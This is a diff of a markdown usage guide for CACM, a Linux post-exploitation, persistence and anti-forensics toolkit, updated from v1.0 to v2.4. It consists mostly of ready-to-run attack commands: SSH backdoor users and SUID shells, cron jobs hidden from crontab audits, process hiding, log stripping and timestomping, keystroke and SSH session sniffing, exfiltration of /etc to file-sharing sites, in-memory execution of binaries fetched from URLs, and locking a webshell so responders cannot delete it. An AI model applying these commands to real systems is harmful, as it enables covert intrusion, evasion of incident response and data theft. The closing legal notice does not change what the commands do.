@@ -1,434 +1,388 @@
-# CACM Tool Usage Guide
+# CACM Tool Usage Guide (v2.4)
 
-> Generated from real command implementations under `commands/` in the current source tree.
-> Project: https://github.com/RuoJi6/CACM
+> Come and catch me · Linux Post-Exploitation / Persistence / Anti-Forensics Toolkit  
+> This guide covers all **43** command modules in v2.4. See the [Reference Table](./CACM-工具速查表---CACM-Tools-Reference-Table) for a one-page summary.
 
----
+## Table of Contents
 
-## 📖 Introduction
-
-**CACM (Come and catch me)** is a Go-based **Linux post-exploitation / persistence / anti-forensics** toolkit. The current version (`v1.0`) ships **37** command modules covering:
-
-- Reconnaissance (port scan, sub-domain enum, secret hunting, EDR/AV detection, Java/Docker info)
-- Network stealth (ghost IP, port multiplexing, TCP forward, covert download/upload)
-- Remote access & transfer (stealth SSH/SCP)
-- Privilege escalation & persistence (SUID shell, SSH backdoor user, silent user switch)
-- Stealth & anti-forensics (process hiding, hidden HOME / tmux, timestomp, log cleaning, secure delete)
-- Data collection (process I/O sniffing, SSH session sniffing)
-- Execution (in-memory binary execution)
-
-Highlights:
-
-- Single static Go binary, easy to upload to a target
-- Built-in i18n (Chinese/English via build tag), explicit ATT&CK mapping
-- Interactive shell **and** single-command modes
-- Embedded compressed resources (fingerprints/config) – UPX-friendly
+- [Quick Start](#quick-start)
+- [Global Options](#global-options)
+- [Reconnaissance](#-reconnaissance)
+- [Network Stealth](#-network-stealth)
+- [Remote Access](#-remote-access)
+- [Persistence](#-persistence)
+- [Privilege Escalation](#-privilege-escalation)
+- [Stealth & Anti-Forensics](#-stealth--anti-forensics)
+- [Execution](#-execution)
+- [Data Collection](#-data-collection)
+- [Cryptography](#-cryptography)
+- [Tool Fetcher](#-tool-fetcher)
+- [Common Aliases](#-common-aliases)
+- [v2.4 What's New](#-v24-whats-new)
+- [Legal Notice](#-legal-notice)
 
 ---
 
-## 🚀 Quick Start
+## Quick Start
 
 ```bash
-# 1. Interactive shell (recommended)
+# Interactive shell
 ./CACM
-CACM> xhelp     # list all available commands
 
-# 2. Single command
-./CACM -c "scan 192.168.1.0/24 -p 22,80,443"
+# One-shot command
+./CACM -c "scan 10.0.0.0/24 -p 1-65535"
 
-# 3. Top-level help
+# Disable colors globally (pipe-friendly)
+./CACM --no-color -c "searchall /etc"
+
+# List all commands
 ./CACM -h
+
+# Show help for a specific command
+./CACM -c "scan -h"
 ```
 
-Common conventions:
+## Global Options
 
-- Every command supports `--help` / `-h`
-- Many commands accept `-o <file>` to write output
-- Network-fetching commands typically support `--unsafe` to skip SSL verification
+| Option | Description |
+|---|---|
+| `-c <command>` | Execute one command without entering the interactive shell |
+| `-h`, `--help` | Show help |
+| `--no-color` | Disable colors globally (new in v2.4) |
 
 ---
 
-## 🛠️ Commands by Category
+## 🔍 Reconnaissance
 
-### 1. Reconnaissance
-
-#### `scan` – Port scan & fingerprinting (T1046)
-
+### `scan` — Port scanner & fingerprinting [T1046]
+High-performance scanner backed by the gogo engine.
 ```bash
-scan 192.168.1.0/24 -p 22,80,443
-scan example.com -p 1-65535 -t 4000
-scan 10.0.0.1 --timeout 5000
+scan 10.0.0.0/24 -p 1-65535 -t 4000          # full-port, 4000 workers
+scan 192.168.1.1 -p top1000 --plugins all    # all plugins
 ```
 
-#### `netspy` – ICMP/ARP host discovery (T1018)
-
+### `netspy` — Host discovery (ICMP/ARP/TCP/UDP) [T1018]
 ```bash
-netspy ping 192.168.1.1
-netspy arp  192.168.1.0/24
-netspy scan 10.0.0.0/24
+netspy scan 192.168.1.0/24                   # auto-select protocol
+netspy scan 10.0.0.0/16 --proto arp
 ```
 
-#### `dns` – Concurrent DNS A resolution (T1590.005)
-
+### `dns` / `rdns` — DNS & reverse DNS [T1590.005]
 ```bash
-dns google.com github.com baidu.com
+dns google.com github.com                    # concurrent A-record resolution
+rdns 8.8.8.8 1.1.1.1                         # via multiple public databases
 ```
 
-#### `rdns` – Reverse DNS via public databases (T1590.005)
-
+### `sub` / `find_subdomains` — Sub-domain enumeration
 ```bash
-rdns 8.8.8.8 1.1.1.1
+sub example.com                              # via crt.sh / ip.thc
+find_subdomains target.com /var/log          # extract from local files
 ```
 
-#### `sub` – Sub-domain enumeration via crt.sh / ip.thc.org (T1590.005)
-
+### `ws` — Server information collection [T1082]
 ```bash
-sub example.com
+ws 10.0.0.1:8080
 ```
 
-#### `find_subdomains` – Extract sub-domains from local files (T1083)
-
-```bash
-find_subdomains target.com
-find_subdomains target.com /var/log /tmp
-```
-
-#### `ws` – Server/host info collection (T1082)
-
-```bash
-ws https://example.com
-ws 192.168.1.1:8080
-```
-
-#### `xpty` – Logged-in users / terminals (T1033)
-
+### `xpty` — List PTYs / logged-in users [T1033]
 ```bash
 xpty
 ```
 
-#### `wfind` – Find writable directories (T1083)
-
+### `wfind` — Find writable directories [T1083]
 ```bash
-wfind /var/www
-wfind /tmp /var/tmp /home
+wfind /var/www /home /tmp
 ```
 
-#### `np` – Secret scanner with CN-friendly patterns (T1552.001)
-
+### `np` — Secret scanner with CN support [T1552.001]
 ```bash
-np /tmp
-np /home/user --force
-np /var/www -o secrets.txt
+np /var/www -o leak.txt                      # try |less -R
 ```
 
-#### `searchall` – Filesystem-wide secret hunt (T1552.001)
-
+### `searchall` — Filesystem-wide secret hunt [T1552.001]
 ```bash
-searchall /home
-searchall / --workers 8 --env
-searchall /var/www --custom-regex "password.*=.*" -o leak.txt
+searchall / --workers 8 --env                          # whole disk + env vars
+searchall /home --suffix .php,.py,.go                  # whitelist suffixes
+searchall /home --exclude-ext .log,.bak,.tmp           # exclude (new in v2.4)
+searchall /etc --pattern 'API_[A-Z_]+=.*'              # custom regex
+```
+**v2.4 priority**: `--exclude-ext` blacklist beats `--suffix` / `--extensions` whitelist (consistent with rsync/find/gitignore).
+
+### `lpe` — In-memory linPEAS / winPEAS [T1068]
+```bash
+lpe --unsafe --timeout=30                    # disk-less
 ```
 
-#### `lpe` – Run linPEAS / winPEAS in-memory (T1068)
-
+### `edr` — EDR / AV / firewall detection [T1518.001]
 ```bash
-lpe
-lpe --download-only
-lpe -u https://custom/linpeas.sh --unsafe --timeout=30
+edr scan -v -o edr.txt
 ```
 
-#### `edr` – Detect EDR/AV/firewall (T1518.001)
-
+### `jarspy` — Java process & JAR analysis [T1592.002]
 ```bash
-edr scan
-edr scan -v
-edr check -o edr_result.txt
-```
-
-#### `jarspy` – Java process / JAR analysis (T1592.002)
-
-```bash
-jarspy --list
 jarspy --list -o /tmp/jars
-jarspy --jps
-jarspy --heapdump heap.hprof
-jarspy --decompile
+jarspy --decompile /tmp/jars/app.jar
+jarspy heapdump 1234 -o heap.hprof
 ```
 
-#### `xdocker` – Docker container discovery & extraction (T1613)
-
+### `xdocker` — Docker container discovery & file extraction [T1613]
 ```bash
 xdocker list
-xdocker images
 xdocker search password
-xdocker extract <container_id> /etc/passwd
+xdocker copy <id> /etc/shadow ./shadow
+```
+
+### `hgrep` — Human-friendly grep [T1083]
+```bash
+hgrep password /etc /home
 ```
 
 ---
 
-### 2. Network Stealth
+## 🌐 Network Stealth
 
-#### `xghostip` – Ghost / virtual source IP (T1090.003, root)
-
+### `xghostip` — Ghost IP (virtual IP + iptables) [T1090.003]
 ```bash
-GHOST_IP=192.168.1.100 xghostip start
+GHOST_IP=10.0.0.99 xghostip start
+GHOST_NAME=kworker xghostip start
 xghostip stop
 ```
 
-| Env var | Purpose |
-|---|---|
-| `GHOST_IP` / `GHOST_IP_WAN` / `GHOST_IP_LAN` | Spoofed IP |
-| `GHOST_NAME` | Process name disguise |
-| `GHOST_IPT` | iptables binary path |
-
-#### `xbounce` – TCP forward proxy (T1090.001)
-
+### `xbounce` — TCP port forwarder [T1090.001]
 ```bash
-xbounce 8888 192.168.1.100 22
-xbounce list
-xbounce stop 8888
+xbounce 8888 10.0.0.5 22
 ```
 
-#### `portmux` – Port multiplexing (T1090.001)
-
+### `portmux` — Port multiplexing with trigger [T1090.001]
 ```bash
-portmux setup 80 192.168.1.100 4444 "USER-AGENT: backdoor"
-portmux activate 80 "trigger_pattern"
-portmux status
-portmux cleanup
+portmux setup 80 1.2.3.4 4444 "X-CMD"
+portmux clean
 ```
 
-#### `dl` – Multi-method download (T1071.001)
-
+### `dl` — Multi-method URL downloader (incl. GitHub proxy) [T1071.001]
 ```bash
-dl https://example.com/f.zip
-dl https://raw.githubusercontent.com/... -g
-dl https://example.com/x.sh --unsafe -o x.sh
-dl https://example.com/f --method=python
+dl https://x.com/f -g -o f                   # -g enables GitHub proxy
+dl https://x.com/f --method openssl
 ```
 
-#### `transfer` – Upload to file-sharing services (T1041)
-
+### `transfer` — Upload to file-sharing services [T1041]
 ```bash
-transfer /tmp/data.tar.gz
-transfer /var/www --name exfil.tar
-transfer /tmp/secret.txt --provider bashupload --unsafe
+transfer dump.tar.gz --provider bashupload
+transfer /etc --provider 0x0                 # auto-tar directories
 ```
 
 ---
 
-### 3. Remote Access
+## 🔁 Remote Access
 
-#### `xssh` – Stealth SSH (T1021.004)
-
-Skips `known_hosts`, uses ControlMaster connection multiplexing, minimizes auth-log footprint.
-
+### `xssh` — Stealth SSH (skips known_hosts, ControlMaster reuse) [T1021.004]
 ```bash
-xssh user@example.com
-xssh root@10.0.0.1 'whoami; id'
-xssh -p 2222 admin@target.com
+xssh user@host 'id'
+xssh -i key.pem user@host
 ```
 
-#### `xscp` – Stealth SCP (T1021.004)
-
+### `xscp` — Stealth SCP [T1021.004]
 ```bash
-xscp /tmp/file user@10.0.0.1:/tmp/
-xscp user@remote:/etc/passwd /tmp/passwd
+xscp /tmp/x user@h:/tmp/
 ```
 
 ---
 
-### 4. Privilege Escalation
+## 🛡️ Persistence
 
-#### `xsu` – Silent user switch (T1134.001, root)
-
-No wtmp/utmp/lastlog footprint.
-
+### `xcron` — Cron persistence (systemd timer + crontab dual backend) 🆕 [T1053.003]
+New in v2.4. Auto-selects the best backend; supports random time jitter and unit-name disguise.
 ```bash
-xsu root
+xcron add /tmp/.r --random 30m                       # default systemd timer, 30 min jitter
+xcron add /tmp/.r --random 30m --bypass-crontab      # systemd only (no crontab footprint)
+xcron list
+xcron remove 1
+xcron remove 1,3,5                                   # batch removal
+```
+
+### `ssh_backdoor` — SSH backdoor user lifecycle [T1136.001]
+```bash
+ssh_backdoor add bk pass123
+ssh_backdoor key bk ~/.ssh/id_rsa.pub
+ssh_backdoor hide bk                         # hide from who/last
+ssh_backdoor protect bk                      # immutable config
+ssh_backdoor del bk
+```
+
+### `suidshell` — SUID shell backdoor [T1548.001]
+```bash
+suidshell create --path=/tmp/.s --immutable
+suidshell delete --path=/tmp/.s
+```
+
+---
+
+## 👤 Privilege Escalation
+
+### `xsu` — Silent user switch (no wtmp/utmp) [T1134.001]
+```bash
 xsu mysql /bin/bash
-xsu nobody whoami
+xsu redis 'cat /etc/shadow'
 ```
 
-#### `suidshell` – SUID shell backdoor (T1548.001, root)
-
-```bash
-suidshell create
-suidshell create --path=/tmp/.sx --immutable
-suidshell create --path=/tmp/.sx --reference=/bin/ls --no-time
-suidshell delete --path=/tmp/.sx
-```
-
-#### `lpe`
-
-See Reconnaissance.
+(`lpe` / `suidshell` covered above.)
 
 ---
 
-### 5. Persistence
+## 🕵️ Stealth & Anti-Forensics
 
-#### `ssh_backdoor` – SSH backdoor user lifecycle (T1136.001, root)
-
+### `hide` — Hide processes (via /proc bind mount) [T1055]
 ```bash
-ssh_backdoor add backup pass123
-ssh_backdoor key backup "ssh-rsa AAAAB3NzaC..."
-ssh_backdoor hide backup
-ssh_backdoor protect
-ssh_backdoor list
-ssh_backdoor remove backup
-ssh_backdoor service start
-```
-
----
-
-### 6. Stealth & Anti-Forensics
-
-#### `hide` – Process hiding via /proc bind mount (T1055, root)
-
-```bash
-hide 12345
+hide 1234
 hide list
-hide unhide 12345
-hide unhide 11,22,33
-hide unhide-all
-hide cleanup
+hide unhide 1234
 ```
 
-#### `xhome` – Hidden temporary HOME (T1564.001)
-
+### `xhome` — Hidden temporary HOME [T1564.001]
 ```bash
-xhome create
-xhome create --path=/tmp/.workspace
-xhome status
-xhome cd
-xhome destroy
+xhome create --path=/tmp/.h
+xhome enter
 ```
 
-#### `xtmux` – Hidden tmux sessions (T1564.001)
-
+### `xtmux` — Hidden tmux sessions [T1564.001]
 ```bash
-xtmux new-session -d -s hidden
-xtmux attach -t hidden
-xtmux list-sessions
+xtmux new -d -s hidden
+xtmux attach hidden
 ```
 
-#### `ctime` – Sync ctime to mtime (T1070.006, root)
-
+### `xlock` — Generic file/directory lock (chattr wrapper) 🆕 [T1222.002]
+New in v2.4. Anti-IR: even root cannot delete/modify until unlocked.
 ```bash
-ctime /tmp/a.txt
-ctime /tmp/a.txt /tmp/b.txt
+xlock /etc/passwd                            # default chattr +i
+xlock /var/log --recursive
+xlock unlock /etc/passwd
+xlock list
 ```
 
-#### `notime` – Run command at reference file's timestamp (T1070.006, root)
-
+### `ctime` / `notime` / `notime_cp` — Timestamp manipulation [T1070.006]
 ```bash
-notime /etc/passwd touch /tmp/newfile
-notime /usr/bin/bash cp /tmp/x /usr/bin/
+ctime /tmp/a.txt                                     # ctime ← mtime
+notime /etc/passwd touch /tmp/a                      # use referenced file's mtime
+notime_cp /etc/passwd /tmp/p                         # preserve all timestamps
 ```
 
-#### `notime_cp` – Copy preserving all timestamps (T1070.006)
-
-```bash
-notime_cp /etc/passwd /tmp/passwd.bak
-notime_cp /original/dir /new/dir
-```
-
-#### `shred` – Overwrite & delete (T1070.004)
-
+### `shred` — Overwrite & remove [T1070.004]
 ```bash
 shred /tmp/x.log
-shred /tmp/a /tmp/b /tmp/c
 ```
 
-#### `xlog` – Strip lines from logs / clear journal (T1070.003, root)
-
+### `xlog` — Log line stripping / journal cleanup [T1070.003]
 ```bash
-xlog "admin login"  /var/log/auth.log
-xlog "curl"         /home/user/.bash_history
-xlog --journal --since="2024-01-01"
+xlog "192.168.1.99" /var/log/auth.log
+xlog --journal "ssh"
 ```
 
-#### `historydel` – Shell history cleanup (T1070.003)
-
+### `historydel` — Shell history management [T1070.003]
 ```bash
 historydel list
-historydel search "curl" root
+historydel search 'wget'
 historydel delrange 10 20
-historydel clear
 ```
 
 ---
 
-### 7. Execution
+## 🧬 Execution
 
-#### `memexec` – In-memory binary execution (T1055)
-
+### `memexec` — In-memory binary execution [T1055]
 ```bash
-memexec /tmp/payload arg1 arg2
-memexec https://example.com/elf
-curl -s https://example.com/elf | memexec
+memexec /tmp/elf arg1 arg2
+memexec https://x.com/elf arg                # straight from URL
+cat elf | memexec - arg                      # stdin
 ```
 
 ---
 
-### 8. Data Collection & Monitoring
+## 📡 Data Collection
 
-#### `tit` – Process stdin/stdout sniffing (T1056.001, root)
-
+### `tit` — Sniff process stdin/stdout (keystroke logging) [T1056.001]
 ```bash
-tit list
 tit 12345 30
-tit 12345 60 --debug
 ```
 
-#### `sshmon` – SSH session / network sniffing (T1040)
-
+### `sshmon` — SSH session sniffing [T1040]
 ```bash
-sshmon start
-sshmon start --size=100 --encrypt --stealth
-sshmon logs --tail=50
-sshmon status
+sshmon start --encrypt
 sshmon stop
-sshmon clean
+sshmon dump --decrypt
 ```
 
 ---
 
-## 🔧 Environment Variables
+## 🔐 Cryptography
+
+### `enc` / `dec` — AES-256-GCM encrypt/decrypt [T1027]
+Key sourced from `HS_TOKEN` env var.
+```bash
+HS_TOKEN=mysecret enc plain.txt out.enc
+HS_TOKEN=mysecret dec out.enc plain.txt
+echo "data" | HS_TOKEN=k enc - -             # stdio
+```
+
+---
+
+## 📥 Tool Fetcher
+
+### `bin` — Static binary downloader [T1105]
+v2.4 adds `P1soda v0.0.6` (Webshell manager) and `qscan v1.8.1` (asset scanner), all three architectures.
+```bash
+bin list
+bin get qscan                                # auto-detect arch
+bin get P1soda --arch linux/arm64
+```
+
+---
+
+## 🧰 Common Aliases (`common`)
 
 ```bash
-export HS_TOKEN="your_secret_key_here"           # AES-256-GCM key
-export CACM_HOME="/tmp/.cacm_workspace"          # Working directory
-export GHOST_IP=192.168.1.100                    # Ghost source IP
-export GHOST_NAME=kworker/u2:1                   # Process-name disguise
+ll        # ls -la
+lt        # ls -lat (sort by time)
+ltr       # ls -latr
+lss       # ls -lS (sort by size)
+lssr      # ls -lSr
+psg X     # ps -ef | grep X | grep -v grep
+lsg X     # ls | grep X
 ```
 
 ---
 
-## 🔐 Privilege Requirements
+## 🆕 v2.4 What's New
 
-| Level | Commands |
-|---|---|
-| Must run as root | `ctime` `notime` `xghostip` `hide` `xlog` `portmux` `xbounce` `ssh_backdoor` `suidshell` `tit` `xsu` |
-| Docker group or root | `xdocker` |
-| Unprivileged OK | All others |
+### 1. `xcron` — Cron persistence
+- **Dual backend**: auto-selects systemd timer (preferred) or crontab.
+- **Random jitter**: `--random 30m` randomises execution time within the window to evade IDS timing.
+- **`--bypass-crontab`**: skip the crontab footprint entirely; systemd only — invisible to `crontab -l` audits.
+- **Batch management**: `xcron remove 1,3,5` removes by list index.
+
+### 2. `xlock` — File lock
+- **chattr wrapper**: default `+i` immutable, can stack `+a` append-only.
+- **Recursive**: `--recursive` for whole directories.
+- **Whitelist exemption**: trusted files can be marked via xattr to skip locking.
+- **Anti-IR**: typical use — lock your webshell/backdoor so even root must `chattr -i` first to remove it.
+
+### 3. `searchall --exclude-ext` — Suffix blacklist
+- **Highest priority**: blacklist beats any whitelist (rsync/find/gitignore semantics).
+- **Multiple forms**: `--exclude-ext` / `--exclude-extensions` / `-xe`, plus `=value` syntax.
+- **Comma-separated**: `.log,.bak,.tmp` or `log,bak,tmp` both accepted.
+
+### 4. `bin` module additions
+- **P1soda v0.0.6**: Webshell manager.
+- **qscan v1.8.1**: high-performance asset scanner.
+- Three architectures: linux/amd64, linux/arm64, windows/amd64.
+
+### 5. `--no-color` global switch
+One-flag ANSI shutdown across every command, friendly to `| grep` / `| less` / log redirection.
+
+### 6. SIGINT fix
+Ctrl+C no longer leaves stray output or zombie processes; all long-running commands exit gracefully.
 
 ---
 
 ## ⚠️ Legal Notice
 
-- For **authorized** penetration testing & security research **only**
-- Obtain **written authorization** before engaging any target
-- Comply with all applicable laws and regulations
-- The authors and maintainers accept **no liability** for misuse
-
----
-
-## 🔗 Links
-
-- Project: https://github.com/RuoJi6/CACM
-- Reference table: [CACM Tools Reference Table](./CACM-工具速查表---CACM-Tools-Reference-Table)
-- 中文手册: [CACM 工具使用教程](./CACM-工具使用教程)
-
----
-*CACM (Come and catch me) – Linux Post-Exploitation / Persistence / Anti-Forensics Toolkit v1.0*
+This toolkit is for **authorised** security research and penetration testing **only**. You must obtain written authorisation from the system owner before use, and comply with all applicable laws. The user bears full responsibility for any unauthorised use.
